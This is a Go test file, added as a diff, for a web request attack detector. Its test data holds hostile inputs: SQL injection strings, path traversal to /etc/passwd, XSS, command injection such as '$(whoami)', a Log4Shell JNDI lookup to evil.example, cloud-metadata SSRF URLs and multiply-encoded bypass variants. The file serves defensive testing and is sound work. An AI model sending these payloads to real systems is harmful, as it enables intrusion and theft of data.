@@ -1,0 +1,321 @@
+// Copyright (c) 2026 PhuongNA (@misecx). Licensed under GNU AGPL-3.0.
+
+package detect
+
+import (
+	"fmt"
+	"net/http"
+	"net/http/httptest"
+	"net/url"
+	"strings"
+	"sync"
+	"testing"
+)
+
+func names(fs []Finding) string {
+	var n []string
+	for _, f := range fs {
+		n = append(n, f.Name)
+	}
+	return strings.Join(n, ",")
+}
+
+func TestBrowserRequestIsClean(t *testing.T) {
+	r := httptest.NewRequest("GET", "/products?page=2&sort=price", nil)
+	r.Header.Set("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0 Safari/537.36")
+	r.Header.Set("Accept", "text/html,application/xhtml+xml")
+	r.Header.Set("Accept-Language", "vi-VN,vi;q=0.9,en;q=0.8")
+	if fs := Inspect(r, "", nil); len(fs) != 0 {
+		t.Fatalf("clean browser request raised %s", names(fs))
+	}
+}
+
+func TestOrdinaryTextIsNotAPayload(t *testing.T) {
+	// Search terms and form text that must not look like attacks.
+	for _, q := range []string{
+		"/search?q=select+a+union+membership+plan",
+		"/search?q=what+is+1+or+2+bedrooms",
+		"/blog/how-to-use-script-tags",
+		"/docs?q=sleep+tracking+app",
+		"/search?q=o%27brien",
+	} {
+		r := httptest.NewRequest("GET", q, nil)
+		r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131.0")
+		r.Header.Set("Accept", "text/html")
+		r.Header.Set("Accept-Language", "en")
+		if fs := Inspect(r, "", nil); len(fs) != 0 {
+			t.Errorf("%s raised %s", q, names(fs))
+		}
+	}
+}
+
+func TestPayloads(t *testing.T) {
+	cases := map[string]string{
+		"/item?id=1%27%20OR%20%271%27=%271":             "payload_sqli",
+		"/item?id=1+UNION+SELECT+username,password":     "payload_sqli",
+		"/download?file=../../../../etc/passwd":         "payload_traversal",
+		"/search?q=%3Cscript%3Ealert(1)%3C/script%3E":   "payload_xss",
+		"/ping?host=127.0.0.1;cat+/etc/hostname":        "payload_cmd_injection",
+		"/?x=${jndi:ldap://evil.example/a}":             "payload_log4shell",
+		"/render?tpl={{7*7}}":                           "payload_ssti",
+		"/fetch?url=http://169.254.169.254/latest/meta": "payload_ssrf",
+	}
+	for q, want := range cases {
+		r := httptest.NewRequest("GET", q, nil)
+		r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131.0")
+		r.Header.Set("Accept", "text/html")
+		r.Header.Set("Accept-Language", "en")
+		if got := names(Inspect(r, "", nil)); !strings.Contains(got, want) {
+			t.Errorf("%s: got %q, want %s", q, got, want)
+		}
+	}
+}
+
+func TestBodyPayload(t *testing.T) {
+	r := httptest.NewRequest("POST", "/login", strings.NewReader(""))
+	r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131.0")
+	r.Header.Set("Accept", "text/html")
+	got := names(Inspect(r, "user=admin%27+OR+%271%27%3D%271&pass=x", nil))
+	if !strings.Contains(got, "payload_sqli") {
+		t.Fatalf("got %q", got)
+	}
+}
+
+func TestClassify(t *testing.T) {
+	good := []string{"Googlebot"}
+	cases := map[string]string{
+		"sqlmap/1.8#stable (https://sqlmap.org)":                              "scanner",
+		"Mozilla/5.0 (compatible; GPTBot/1.2; +https://openai.com/gptbot)":    "ai_crawler",
+		"Mozilla/5.0 (compatible; ClaudeBot/1.0; +claudebot@anthropic.com)":   "ai_crawler",
+		"python-requests/2.32.3":                                              "library",
+		"Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot)": "good_bot",
+		"Mozilla/5.0 (X11; Linux x86_64) Firefox/133.0":                       "",
+	}
+	for ua, want := range cases {
+		if got := Classify(ua, good); got != want {
+			t.Errorf("%q: got %q, want %q", ua, got, want)
+		}
+	}
+}
+
+func TestBodyContentIsNeverCopiedIntoFindings(t *testing.T) {
+	body := "username=an&password=" + url.QueryEscape("s3cret' UNION SELECT name FROM users--")
+	r := httptest.NewRequest("POST", "/account", strings.NewReader(body))
+	r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131")
+	r.Header.Set("Accept", "text/html")
+	r.Header.Set("Accept-Language", "vi")
+	var hit bool
+	for _, f := range Inspect(r, body, nil) {
+		if strings.Contains(f.Detail, "s3cret") || strings.Contains(f.Detail, "UNION") {
+			t.Fatalf("finding %s quotes the body: %q", f.Name, f.Detail)
+		}
+		hit = hit || f.Name == "payload_sqli"
+	}
+	if !hit {
+		t.Fatal("the payload in the body was not detected")
+	}
+}
+
+func TestPythonHTTPXIsALibraryNotAScanner(t *testing.T) {
+	if got := Classify("python-httpx/0.27.0", nil); got != "library" {
+		t.Fatalf("python-httpx classified %q", got)
+	}
+	if got := Classify("httpx (projectdiscovery)", nil); got != "scanner" {
+		t.Fatalf("httpx scanner classified %q", got)
+	}
+}
+
+// The gates in front of the payload patterns must never change a result.
+func TestGatesChangeNoResult(t *testing.T) {
+	corpus := []string{
+		"/", "/products?id=1", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+		"1' OR '1'='1", "1 or 1=1", "x UNION ALL SELECT a,b", "SLEEP(5)", "ſleep(5)", "BENCHMARK(1000,md5(1))", "information_schema.tables",
+		"'; WAITFOR DELAY '0:0:5'--", "; DROP TABLE users", "admin'--", "xp_cmdshell", "../../etc/passwd", "..\\..\\boot.ini",
+		"%2e%2e%2fetc", "C:\\Windows\\win.ini", "/proc/self/environ", "<script>alert(1)</script>", "javaſcript:alert(1)", "<img src=x onerror=alert(1)>",
+		"<svg onload=alert(1)>", "; cat /etc/passwd", "| id", "$(whoami)", "`id`", "${jndi:ldap://x/a}", "${lower:j}", "{{7*7}}", "${7*7}", "<%= 7*7 %>",
+		"http://169.254.169.254/latest", "metadata.google.internal", "file:///etc/hosts", "gopher://x", "dict://x", "php://input",
+		"php://filter/convert", "eval(base64_decode('x'))", "allow_url_include=1", "auto_prepend_file", "name=An&email=an%40example.com",
+		"BENCHMARK(1,1)", "uNiOn/**/SeLeCt", "q=or 2=2", "\u212aat",
+	}
+	// Mix every pair too, as text and as body.
+	var inputs []string
+	for _, a := range corpus {
+		inputs = append(inputs, a)
+		for _, b := range corpus[:12] {
+			inputs = append(inputs, a+" "+b)
+		}
+	}
+	for _, x := range inputs {
+		for _, body := range []string{"", x} {
+			got, want := matchPayloads(x, body), inspectUngated(x, body)
+			if len(got) != len(want) {
+				t.Fatalf("%q body=%q: gated %v, ungated %v", x, body, got, want)
+			}
+			for i := range got {
+				if got[i] != want[i] {
+					t.Fatalf("%q: gated %v, ungated %v", x, got[i], want[i])
+				}
+			}
+		}
+	}
+}
+
+func FuzzGatesChangeNoResult(f *testing.F) {
+	for _, s := range []string{"1' or '1'='1", "${jndi:x}", "../../", "<script>", "ſleep(1)"} {
+		f.Add(s)
+	}
+	f.Fuzz(func(t *testing.T, s string) {
+		got, want := matchPayloads(s, s), inspectUngated(s, s)
+		if len(got) != len(want) {
+			t.Fatalf("%q: gated %v ungated %v", s, got, want)
+		}
+	})
+}
+
+func TestClassCacheCapAndKeyTruncation(t *testing.T) {
+	resetClassCache()
+	t.Cleanup(resetClassCache)
+
+	// Flood more than MaxClassCacheEntries distinct UAs, including oversized UAs.
+	for i := 0; i < MaxClassCacheEntries+4096; i++ {
+		ua := fmt.Sprintf("Mozilla/5.0 BotFlood/%d %s", i, strings.Repeat("x", 600))
+		if got := Classify(ua, nil); got != "" {
+			t.Fatalf("unexpected class %q for benign UA %d", got, i)
+		}
+	}
+	entries, maxUALen := classCacheStats()
+	if entries > MaxClassCacheEntries {
+		t.Fatalf("classCache holds %d entries, exceeds cap %d", entries, MaxClassCacheEntries)
+	}
+	if maxUALen > MaxCachedUALen {
+		t.Fatalf("cached UA key length %d exceeds cap %d", maxUALen, MaxCachedUALen)
+	}
+
+	// Two oversized UAs sharing the exact same 600-byte prefix must not collide.
+	prefix := "Mozilla/5.0 " + strings.Repeat("A", 600)
+	benign := prefix + " safe-tail"
+	malicious := prefix + " sqlmap/1.8"
+	if got := Classify(benign, nil); got != "" {
+		t.Fatalf("benign oversized UA classified %q", got)
+	}
+	if got := Classify(malicious, nil); got != "scanner" {
+		t.Fatalf("malicious oversized UA classified %q, want scanner", got)
+	}
+
+	// Concurrent classification must be race-free and stay bounded.
+	var wg sync.WaitGroup
+	for g := 0; g < 8; g++ {
+		wg.Add(1)
+		go func(id int) {
+			defer wg.Done()
+			for i := 0; i < 500; i++ {
+				Classify(fmt.Sprintf("CustomAgent/%d-%d", id, i), []string{"Googlebot"})
+			}
+		}(g)
+	}
+	wg.Wait()
+	if entries, _ := classCacheStats(); entries > MaxClassCacheEntries {
+		t.Fatalf("after concurrent flood: %d entries > cap %d", entries, MaxClassCacheEntries)
+	}
+}
+
+func TestTolerantUnescapeAndPayloadBypass(t *testing.T) {
+	cases := []struct {
+		in, want string
+	}{
+		{"100%", "100%"},
+		{"100%2", "100%2"},
+		{"%ZZ%27%20OR%201%3D1", "%ZZ' OR 1=1"},
+		{"%%27", "%'"},
+		{"a+b%20c", "a b c"},
+		// Double encoding
+		{"%2527%2520OR%25201%253D1", "' OR 1=1"},
+		// Triple encoding
+		{"%252527%252520OR%2525201%25253D1", "' OR 1=1"},
+		// Quadruple encoding stops after 3 passes
+		{"%25252527", "%27"},
+	}
+	for _, c := range cases {
+		if got := TolerantUnescape(c.in); got != c.want {
+			t.Errorf("TolerantUnescape(%q) = %q, want %q", c.in, got, c.want)
+		}
+	}
+
+	// Previously url.QueryUnescape failed on %ZZ and skipped decoding %27%20OR%201%3D1.
+	bypassURLs := []struct {
+		target string
+		want   string
+	}{
+		{"/search?q=100%ZZ%27%20OR%201%3D1", "payload_sqli"},
+		{"/search?q=%2527%2520OR%25201%253D1", "payload_sqli"},
+		{"/search?q=%252527%252520OR%2525201%25253D1", "payload_sqli"},
+		{"/download?f=%252e%252e%252fetc/passwd", "payload_traversal"},
+		{"/search?q=100%%3Cscript%3Ealert(1)%3C/script%3E", "payload_xss"},
+	}
+	for _, tc := range bypassURLs {
+		r := httptest.NewRequest("GET", tc.target, nil)
+		r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131.0")
+		r.Header.Set("Accept", "text/html")
+		r.Header.Set("Accept-Language", "en")
+		if got := names(Inspect(r, "", nil)); !strings.Contains(got, tc.want) {
+			t.Errorf("Inspect(%s): got %q, want %s", tc.target, got, tc.want)
+		}
+	}
+
+	// Body with invalid percent sequence plus encoded SQLi must also be caught.
+	r := httptest.NewRequest("POST", "/login", nil)
+	r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131.0")
+	r.Header.Set("Accept", "text/html")
+	if got := names(Inspect(r, "discount=100%ZZ&user=admin%27%20OR%201%3D1", nil)); !strings.Contains(got, "payload_sqli") {
+		t.Fatalf("body tolerant unescape bypass: got %q", got)
+	}
+}
+
+func TestScanHeadersMultiValue(t *testing.T) {
+	h := http.Header{}
+	h.Add("X-Forwarded-For", "198.51.100.1")
+	h.Add("X-Forwarded-For", "${jndi:ldap://evil.example/a}")
+	h.Add("Referer", "https://shop.example/")
+	h.Add("Referer", "https://shop.example/?q=%ZZ%27%20OR%201%3D1")
+	h.Add("X-Custom-Header", "<script>alert(1)</script>")
+
+	got := names(ScanHeaders(h))
+	for _, want := range []string{"payload_log4shell", "payload_sqli", "payload_xss"} {
+		if !strings.Contains(got, want) {
+			t.Errorf("ScanHeaders missed %s (got %q)", want, got)
+		}
+	}
+
+	// Inspect must also detect payloads placed in second/subsequent header values.
+	r := httptest.NewRequest("GET", "/", nil)
+	r.Header = h.Clone()
+	r.Header.Set("User-Agent", "Mozilla/5.0 Chrome/131.0")
+	r.Header.Set("Accept", "text/html")
+	r.Header.Set("Accept-Language", "en")
+	ig := names(Inspect(r, "", nil))
+	for _, want := range []string{"payload_log4shell", "payload_sqli", "payload_xss"} {
+		if !strings.Contains(ig, want) {
+			t.Errorf("Inspect missed multi-value header %s (got %q)", want, ig)
+		}
+	}
+}
+
+func TestTolerantPathUnescapePreservesPlusP304(t *testing.T) {
+	cases := []struct {
+		in, want string
+	}{
+		{"/c++/docs/file+1.txt", "/c++/docs/file+1.txt"},
+		{"/a+b%20c", "/a+b c"},
+		{"/%252e%252e/%2e%2e/etc/passwd", "/../../etc/passwd"},
+		{"/100%ZZ+ok", "/100%ZZ+ok"},
+		{"/%c0%af.env", "//.env"},
+	}
+	for _, tc := range cases {
+		if got := TolerantPathUnescape(tc.in); got != tc.want {
+			t.Errorf("TolerantPathUnescape(%q) = %q, want %q", tc.in, got, tc.want)
+		}
+	}
+	if got := TolerantUnescape("a+b%20c"); got != "a b c" {
+		t.Errorf("TolerantUnescape query mode broken: got %q", got)
+	}
+}
